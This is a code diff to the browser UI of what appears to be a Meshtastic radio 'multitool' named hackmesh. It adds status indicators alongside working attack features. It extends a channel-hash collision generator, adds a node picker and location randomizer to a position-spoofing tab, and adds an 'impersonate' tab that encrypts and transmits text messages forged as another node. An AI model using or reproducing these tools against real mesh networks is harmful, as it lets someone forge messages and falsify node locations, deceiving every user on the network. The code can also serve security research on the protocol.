@@ -74,6 +74,22 @@ const gps = state({
 });
 const timeform = state({ dt: "", tz: -new Date().getTimezoneOffset() });
 
+// Live device status for the top-bar indicators (battery + TX/RX activity aren't
+// in the WS stream), polled from /api/status. Flat scalars so reads are reactive.
+const sys = state({ battPresent: false, soc: 0, charging: false, txAgo: -1, rxAgo: -1, gEnabled: false, gfix: false, gsats: 0 });
+function pollStatus() {
+  fetch("/api/status").then((r) => r.json()).then((s) => {
+    sys.battPresent = !!(s.batt && s.batt.present);
+    sys.soc = s.batt ? s.batt.soc : 0;
+    sys.charging = !!(s.batt && s.batt.charging);
+    sys.txAgo = s.radio ? s.radio.tx_ago_ms : -1;
+    sys.rxAgo = s.radio ? s.radio.rx_ago_ms : -1;
+    sys.gEnabled = !!(s.gps && s.gps.enabled);
+    sys.gfix = !!(s.gps && s.gps.fix);
+    sys.gsats = s.gps ? s.gps.sats : 0;
+  }).catch(() => {});
+}
+
 // Key + channel store (mirrors the device NVS), fed by the WS keys/channels
 // envelopes; edited in Settings and pushed back via setKeys/setChannels.
 const store = state({ keys: [], channels: [] });
@@ -377,6 +393,8 @@ function connect() {
 if (typeof location !== "undefined") {
   if (document.readyState === "complete") connect();
   else window.addEventListener("load", connect, { once: true });
+  setInterval(pollStatus, 1500);  // top-bar battery / TX-RX / GPS indicators
+  pollStatus();
 }
 
 // --- sidebar: filtered + scroll-virtualized packet list ----------------------
@@ -384,7 +402,12 @@ const vp = state({ top: 0, h: 400 });
 const sideW = state({ w: parseInt(localStorage.getItem("hm-sidew"), 10) || 360 }); // resizable
 // Togglable packet-list columns (persisted). Hidden via a reactive class so it
 // works without re-rendering the virtualized rows.
-const COLS = ["ts", "dir", "node", "type", "rssi"];
+const COLS = ["ts", "dir", "node", "type", "chan", "rssi"];
+// Resolve a header channel-hash byte to a configured channel name, else "0xNN".
+const chanName = (h) => {
+  const c = store.channels.find((x) => (x.hash & 0xff) === (h & 0xff));
+  return c && c.name ? c.name : "0x" + hx(h, 2);
+};
 const loadCols = () => { const d = { ts: true, dir: true, node: true, type: true, rssi: true }; try { return { ...d, ...(JSON.parse(localStorage.getItem("hm-cols")) || {}) }; } catch { return d; } };
 const cols = state(loadCols());
 const saveCols = () => { try { localStorage.setItem("hm-cols", JSON.stringify(cols)); } catch { /* quota */ } };
@@ -425,6 +448,7 @@ function packetRow(p) {
         const pn = portnumOf(p);
         return pn ? pn.replace("_APP", "") : dec[p.id] ? "enc" : "…";
       }),
+      el("span", { class: () => "pk-chan" + colHid("chan") }, () => (p.hdr.ok ? chanName(p.hdr.channel) : "")),
       el("span", { class: () => "pk-rssi" + colHid("rssi") }, p.rssi + "dBm"),
     ]
   );
@@ -996,26 +1020,67 @@ function nodesTab() {
 
 // Channel hash is one byte = xor(name) ⊕ xor(key). Craft a name that collides a
 // target hash under a given key: fix the xor by appending 1–2 printable chars.
-const coll = state({ target: "0x1f", key: "AQ==", base: "hackmesh", result: "" });
-function findCollision(target, keyB64, base) {
+// channelHash(base+suffix,key) = channelHash(base,key) ^ xor(suffix). So any
+// suffix whose byte-xor == delta collides with the target hash — there are many.
+// A generator yields them lazily (1-, 2-, then 3-char printable suffixes) so the
+// UI can paginate instead of returning a single result.
+function* collisions(target, keyB64, base) {
   const delta = channelHash(base, keyB64) ^ (target & 0xff);
-  if (delta === 0) return base;
-  for (let x = 0x20; x <= 0x7e; x++) if (x === delta) return base + String.fromCharCode(x);
-  for (let x = 0x20; x <= 0x7e; x++) { const y = x ^ delta; if (y >= 0x20 && y <= 0x7e) return base + String.fromCharCode(x, y); }
-  return base + String.fromCharCode(delta); // fallback (non-printable)
+  if (delta === 0) yield base;                                       // base already matches
+  if (delta >= 0x20 && delta <= 0x7e) yield base + String.fromCharCode(delta);  // 1 char
+  for (let a = 0x20; a <= 0x7e; a++) {                               // 2 chars
+    const b = a ^ delta;
+    if (delta !== 0 && b >= 0x20 && b <= 0x7e) yield base + String.fromCharCode(a, b);
+  }
+  for (let a = 0x20; a <= 0x7e; a++)                                 // 3 chars — lots
+    for (let b = 0x20; b <= 0x7e; b++) {
+      const c = a ^ b ^ delta;
+      if (c >= 0x20 && c <= 0x7e) yield base + String.fromCharCode(a, b, c);
+    }
+}
+const coll = state({ target: "0x1f", key: "AQ==", base: "hackmesh", results: [], done: false });
+let collGen = null;  // live generator (not plain — kept out of state)
+function collPage(n) {
+  if (!collGen) return;
+  const out = coll.results.slice();
+  for (let i = 0; i < n; i++) {
+    const r = collGen.next();
+    if (r.done) { coll.done = true; break; }
+    out.push({ name: r.value, hash: channelHash(r.value, coll.key) });
+  }
+  coll.results = out;  // reassign so the proxy sees the change
+}
+function collStart() {
+  collGen = collisions(parseInt(coll.target, 16) || 0, coll.key, coll.base);
+  coll.results = [];
+  coll.done = false;
+  collPage(20);
 }
 function collisionTab() {
   return el("div", { class: "settings" }, [
     el("div", { class: "section-title" }, "CHANNEL COLLISION"),
-    el("p", { class: "dim" }, "the header carries only a 1-byte channel hash (xor of name ⊕ key) — many names collide; craft one that matches a target channel"),
+    el("p", { class: "dim" }, "the header carries only a 1-byte channel hash (xor of name ⊕ key) — many names collide; generate names that all match a target channel"),
     el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "target hash"), el("input", { class: "keyin", spellcheck: "false", bind: [coll, "target"] })]),
     el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "key (b64)"), el("input", { class: "keyin", spellcheck: "false", bind: [coll, "key"] })]),
     el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "base name"), el("input", { class: "keyin", spellcheck: "false", bind: [coll, "base"] })]),
-    el("button", { class: "btn go", onclick: () => {
-      const name = findCollision(parseInt(coll.target, 16) || 0, coll.key, coll.base);
-      coll.result = `"${name}"  →  hash 0x${channelHash(name, coll.key).toString(16).padStart(2, "0")}`;
-    } }, "find colliding name"),
-    el("p", { class: "todo" }, () => coll.result || "—"),
+    el("div", { class: "keyrow" }, [
+      el("button", { class: "btn go", onclick: () => collStart() }, "find colliding names"),
+      el("button", { class: "btn", onclick: () => collPage(20) }, () => coll.done ? "(no more)" : "more"),
+    ]),
+    el("div", { class: "netgrid" }, () => coll.results.flatMap((r) => [
+      el("div", { class: "ng-k" }, "0x" + r.hash.toString(16).padStart(2, "0")),
+      el("div", {}, JSON.stringify(r.name)),
+    ])),
+    el("p", { class: "dim" }, () => coll.results.length ? `${coll.results.length} name(s)${coll.done ? " (exhausted)" : ""}` : "—"),
+  ]);
+}
+
+// <select> of known nodes (from the persisted `nodes` registry) -> onpick(hexId).
+// Options are a thunk so the list stays current as NodeInfo arrives.
+function nodePicker(onpick) {
+  return el("select", { class: "keyin", onchange: (e) => { if (e.target.value) onpick((e.target.value >>> 0).toString(16)); } }, () => [
+    el("option", { value: "" }, "pick from node db…"),
+    ...Object.keys(nodes).map((id) => el("option", { value: id }, (nodes[id].short || nodes[id].long || "?") + " " + nodeIdStr(id))),
   ]);
 }
 
@@ -1053,11 +1118,70 @@ function positionTab() {
   return el("div", { class: "settings" }, [
     el("div", { class: "section-title" }, "POSITION SPOOF"),
     el("p", { class: "dim" }, "send a fake POSITION_APP as another node — poisons its location in every peer's NodeDB (works cross-channel via any bridge)"),
+    el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "node db"), nodePicker((hex) => (pos.from = hex))]),
     row("target id (hex)", "from", "e.g. da56f678"),
     row("latitude", "lat"), row("longitude", "lon"), row("altitude (m)", "alt"),
+    el("button", { class: "btn", onclick: () => { pos.lat = (Math.random() * 180 - 90).toFixed(4); pos.lon = (Math.random() * 360 - 180).toFixed(4); } }, "randomize location"),
     row("channel hash", "channel"), row("key (base64)", "key"),
     el("button", { class: "btn go", onclick: sendPosition }, "send position"),
     el("p", { class: "todo" }, () => pos.status || "—"),
+  ]);
+}
+
+// Impersonate — send a TEXT_MESSAGE_APP spoofed as a chosen node on a chosen
+// channel (crafted client-side, TX'd via /api/tx).
+const imp = state({ from: "", to: "", text: "hello mesh", channel: "0x08", key: "AQ==", status: "" });
+function impPickChannel(idx) {
+  const c = store.channels[idx];
+  if (!c) return; // "(custom)"
+  imp.channel = "0x" + hx(c.hash & 0xff, 2);
+  const k = store.keys.find((x) => x.id === c.key_id);
+  imp.key = k && k.psk && k.psk.length ? b64enc(k.psk) : "AQ==";
+}
+async function sendImpersonate() {
+  const from = (parseInt(imp.from, 16) || 0) >>> 0;
+  if (!from) { imp.status = "need spoof id (hex) — pick a node"; return; }
+  if (!imp.text) { imp.status = "empty message"; return; }
+  const to = imp.to ? (parseInt(imp.to, 16) >>> 0) : 0xffffffff;
+  const plain = encodeData({ portnum: "TEXT_MESSAGE_APP", payload: imp.text });
+  const id = (Math.random() * 0x100000000) >>> 0;
+  try {
+    const ct = await encrypt(plain, { id, from }, imp.key);
+    const pkt = new Uint8Array(16 + ct.length);
+    const dv = new DataView(pkt.buffer);
+    dv.setUint32(0, to, true);    // to (broadcast unless set)
+    dv.setUint32(4, from, true);  // from = spoofed node
+    dv.setUint32(8, id, true);
+    pkt[12] = 0x63;               // flags: hop_limit 3, hop_start 3
+    pkt[13] = (parseInt(imp.channel, 16) || 0) & 0xff;  // channel hash
+    pkt.set(ct, 16);
+    await http("").tx(pkt);
+    imp.status = `sent ${pkt.length} B ✓`;
+  } catch (e) { imp.status = "failed: " + (e.message || e); }
+}
+function impersonateTab() {
+  const row = (label, key, ph) => el("div", { class: "keyrow" }, [
+    el("span", { class: "keylbl" }, label),
+    el("input", { class: "keyin", spellcheck: "false", placeholder: ph || "", bind: [imp, key] }),
+  ]);
+  return el("div", { class: "settings" }, [
+    el("div", { class: "section-title" }, "IMPERSONATE"),
+    el("p", { class: "dim" }, "send a text message spoofed as another node on a chosen channel — appears to come from that node in every peer's client"),
+    el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "node db"), nodePicker((hex) => (imp.from = hex))]),
+    row("spoof id (hex)", "from", "e.g. da56f678"),
+    row("to (hex, blank = bcast)", "to", "broadcast"),
+    el("div", {}, () => el("div", { class: "keyrow" }, [
+      el("span", { class: "keylbl" }, "channel"),
+      el("select", { class: "keyin", onchange: (e) => impPickChannel(+e.target.value) }, [
+        el("option", { value: "-1" }, "(custom)"),
+        ...store.channels.map((c, i) => el("option", { value: String(i) }, c.name || "(unnamed)")),
+      ]),
+    ])),
+    row("channel hash (hex)", "channel"),
+    row("key (base64)", "key"),
+    el("div", { class: "keyrow" }, [el("span", { class: "keylbl" }, "message"), el("input", { class: "keyin", spellcheck: "false", bind: [imp, "text"] })]),
+    el("button", { class: "btn go", onclick: sendImpersonate }, "send message"),
+    el("p", { class: "todo" }, () => imp.status || "—"),
   ]);
 }
 
@@ -1068,6 +1192,7 @@ const TABS = {
   ...Object.fromEntries(TOOLS.map((t) => [t.id, { label: t.label, view: t.view }])),
   networking: { label: "networking", view: networkingTab },
   nodes: { label: "node db", view: nodesTab },
+  impersonate: { label: "impersonate", view: impersonateTab },
   position: { label: "position spoof", view: positionTab },
   collision: { label: "collision", view: collisionTab },
   settings: { label: "settings", view: settingsTab },
@@ -1094,7 +1219,18 @@ if (root)
     el("header", { class: "topbar" }, [
       el("span", { class: "brand" }, "hackmesh"),
       el("span", { class: "tagline" }, "meshtastic multitool"),
-      el("span", { class: () => "link link-" + ui.status }, () => "● " + ui.status),
+      el("div", { class: "sysbar" }, [
+        // GPS: off / searching / fix+sats
+        el("span", { class: () => "sysind" + (sys.gfix ? " on" : sys.gEnabled ? " warn" : "") },
+          () => sys.gEnabled ? (sys.gfix ? "GPS " + sys.gsats : "GPS…") : "GPS off"),
+        // battery: SoC % + charging bolt
+        el("span", { class: () => "sysind" + (sys.charging ? " on" : sys.battPresent && sys.soc <= 15 ? " warn" : "") },
+          () => sys.battPresent ? sys.soc + "%" + (sys.charging ? "⚡" : "") : "batt —"),
+        // radio activity in the last ~2s (poll cadence)
+        el("span", { class: () => { const t = sys.txAgo >= 0 && sys.txAgo < 2000, r = sys.rxAgo >= 0 && sys.rxAgo < 2000; return "sysind" + (t ? " warn" : r ? " on" : ""); } },
+          () => (sys.txAgo >= 0 && sys.txAgo < 2000) ? "▲TX" : (sys.rxAgo >= 0 && sys.rxAgo < 2000) ? "▼RX" : "· rf"),
+        el("span", { class: () => "link link-" + ui.status }, () => "● " + ui.status),
+      ]),
     ]),
     el("div", { class: "layout" }, [sidebar(), resizer(), main()]),
   ]);
